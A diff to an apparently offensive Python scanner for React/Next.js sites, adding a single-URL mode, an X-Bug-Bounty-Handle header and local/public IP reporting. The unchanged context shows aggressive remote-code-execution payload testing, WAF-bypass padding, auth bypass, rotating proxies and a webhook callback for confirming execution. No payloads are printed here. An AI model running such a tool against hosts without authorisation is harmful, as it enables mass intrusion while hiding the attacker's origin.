@@ -116,6 +116,7 @@ import os
 import ssl
 import secrets
 import string
+import socket
 
 # Only suppress specific SSL warnings when explicitly requested
 # warnings.filterwarnings('ignore', message='Unverified HTTPS request')
@@ -153,6 +154,27 @@ class LogWriter:
             self.log_file.write(f"Session ended - {datetime.now().isoformat()}\n")
             self.log_file.write(f"{'='*60}\n")
             self.log_file.close()
+
+
+def get_public_ip(proxies=None, timeout=5):
+    """Get public IP address (through proxy if configured)"""
+    try:
+        response = requests.get('https://api.ipify.org?format=json', timeout=timeout, proxies=proxies, verify=False)
+        return response.json().get('ip', 'unknown')
+    except (requests.RequestException, ValueError, KeyError):
+        return 'unknown'
+
+
+def get_local_ip():
+    """Get local IP address"""
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80))
+        ip = s.getsockname()[0]
+        s.close()
+        return ip
+    except Exception:
+        return 'unknown'
 
 
 # Internal domain patterns to skip (saves bandwidth on unreachable hosts)
@@ -299,7 +321,7 @@ class PayloadTester:
     # WAF bypass junk data size (bytes)
     DEFAULT_WAF_JUNK_SIZE = 128 * 1024  # 128KB
 
-    def __init__(self, callback_url=None, waf_junk_size=None, timeout=15):
+    def __init__(self, callback_url=None, waf_junk_size=None, timeout=15, researcher=None):
         """
         Initialize payload tester.
 
@@ -307,11 +329,13 @@ class PayloadTester:
             callback_url: Webhook URL for RCE verification (or CALLBACK_URL env var)
             waf_junk_size: Size of junk data for WAF bypass (default: 128KB)
             timeout: Request timeout in seconds
+            researcher: Bug bounty handle for X-Bug-Bounty-Handle header
         """
         # Check environment variable first, then argument
         self.callback_url = callback_url or os.environ.get('CALLBACK_URL')
         self.waf_junk_size = waf_junk_size or self.DEFAULT_WAF_JUNK_SIZE
         self.timeout = timeout
+        self.researcher = researcher
         self._lock = threading.Lock()
 
         # Stats
@@ -758,6 +782,9 @@ class PayloadTester:
                         'Next-Action': 'x',
                         'Accept': '*/*',
                     }
+                    # Add researcher handle if provided
+                    if self.researcher:
+                        req_headers['X-Bug-Bounty-Handle'] = self.researcher
                     if headers:
                         req_headers.update(headers)
 
@@ -1466,7 +1493,7 @@ class ReactScanner:
                  ca_cert=None, skip_internal=True, enable_cache=True,
                  enable_auth_bypass=True, enable_payload_test=True,
                  enable_waf_bypass=True, callback_url=None, safe_mode=False,
-                 enable_cve_correlation=True):
+                 enable_cve_correlation=True, researcher=None):
         self.timeout = timeout
         self.threads = threads
         self.verbose = verbose
@@ -1490,10 +1517,14 @@ class ReactScanner:
         # Callback URL for RCE verification (from arg or CALLBACK_URL env var)
         self.callback_url = callback_url or os.environ.get('CALLBACK_URL')
 
+        # Researcher handle for X-Bug-Bounty-Handle header
+        self.researcher = researcher
+
         # Initialize PayloadTester for active RCE testing
         self.payload_tester = PayloadTester(
             callback_url=self.callback_url,
-            timeout=timeout
+            timeout=timeout,
+            researcher=researcher
         ) if self.enable_payload_test else None
 
         # Bandwidth optimization components
@@ -4171,6 +4202,9 @@ UPDATES in v2.1:
   - React 19.x specific detection
 
 Examples:
+  # Single target mode (like math_poc.py)
+  python3 react_scanner_proxy.py -u https://target.com --callback "$CALLBACK_URL"
+
   # Full aggressive scan with callback (RECOMMENDED)
   export CALLBACK_URL="https://webhook.site/YOUR-ID"
   python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY"
@@ -4184,6 +4218,9 @@ Examples:
   # Disable specific features
   python3 react_scanner_proxy.py -f targets.txt --no-payload-test --no-waf-bypass
 
+  # With researcher handle for bug bounty
+  python3 react_scanner_proxy.py -u https://target.com --researcher yourhandle
+
   # Verbose scan with logging
   python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY" -v -o results.json --log-file scan.log
 
@@ -4194,12 +4231,17 @@ Environment Variables:
         """
     )
     
-    parser.add_argument('-f', '--file', required=True,
+    # Target input (one required)
+    parser.add_argument('-f', '--file',
                        help='File containing list of targets')
+    parser.add_argument('-u', '--url',
+                       help='Single target URL (like math_poc.py) - alternative to -f')
     parser.add_argument('-o', '--output',
                        help='Output file for results')
     parser.add_argument('--format', choices=['json', 'csv', 'txt'], default='json',
                        help='Output format (default: json)')
+    parser.add_argument('--researcher', default='security-researcher',
+                       help='Bug bounty handle for X-Bug-Bounty-Handle header (default: security-researcher)')
     
     # Proxy settings
     parser.add_argument('--proxy',
@@ -4270,6 +4312,24 @@ Environment Variables:
 
     args = parser.parse_args()
 
+    # Validate target input - must have either -f or -u
+    if not args.file and not args.url:
+        parser.error("Either -f/--file or -u/--url is required")
+    if args.file and args.url:
+        parser.error("Cannot use both -f/--file and -u/--url - choose one")
+
+    # Handle single target mode (-u)
+    single_target_mode = False
+    temp_file = None
+    if args.url:
+        single_target_mode = True
+        # Create temporary file with single URL
+        import tempfile
+        temp_file = tempfile.NamedTemporaryFile(mode='w', suffix='.txt', delete=False)
+        temp_file.write(args.url.strip() + '\n')
+        temp_file.close()
+        args.file = temp_file.name
+
     # Set up logging to file if requested
     log_writer = None
     if args.log_file:
@@ -4287,12 +4347,22 @@ Environment Variables:
 
     print("[!] THREAT ALERT: Active exploitation by APT groups")
     print("[!] Chinese threat actors exploiting since Dec 3, 2025")
+
+    if single_target_mode:
+        print(f"[\033[96mSINGLE TARGET MODE\033[0m] Testing: {args.url}")
+
     if args.safe_mode:
         print("[\033[93mSAFE MODE\033[0m] Active testing disabled - indicator-only scan")
     else:
         print("[\033[91mAGGRESSIVE MODE\033[0m] RCE payload testing ENABLED")
-    print()
-    
+
+    if args.researcher:
+        print(f"[+] Researcher: {args.researcher}")
+
+    # Log local and public IP addresses
+    local_ip = get_local_ip()
+    print(f"[+] Local IP: {local_ip}")
+
     # Initialize proxy manager
     proxy_manager = None
     if args.proxy:
@@ -4325,7 +4395,15 @@ Environment Variables:
     else:
         print("[*] No proxy specified, running without proxies")
         print("[*] Tip: Use --proxy-url for Webshare.io rotating endpoint (easier)")
-    
+
+    # Get public IP (through proxy if configured)
+    proxies = None
+    if proxy_manager:
+        proxies = {'http': proxy_manager.rotating_proxy, 'https': proxy_manager.rotating_proxy}
+    public_ip = get_public_ip(proxies=proxies)
+    print(f"[+] Public IP (exit node): {public_ip}")
+    print()
+
     # Determine skip_internal setting
     skip_internal = not args.no_skip_internal
 
@@ -4356,7 +4434,8 @@ Environment Variables:
         enable_waf_bypass=enable_waf_bypass,
         callback_url=callback_url,
         safe_mode=args.safe_mode,
-        enable_cve_correlation=enable_cve_correlation
+        enable_cve_correlation=enable_cve_correlation,
+        researcher=args.researcher
     )
 
     # Show optimization settings
@@ -4563,6 +4642,13 @@ Environment Variables:
         log_writer.close()
         sys.stdout = log_writer.terminal
         print(f"\n[+] Log saved to: {args.log_file}")
+
+    # Clean up temp file for single target mode
+    if single_target_mode and temp_file:
+        try:
+            os.unlink(temp_file.name)
+        except Exception:
+            pass
 
 
 if __name__ == '__main__':
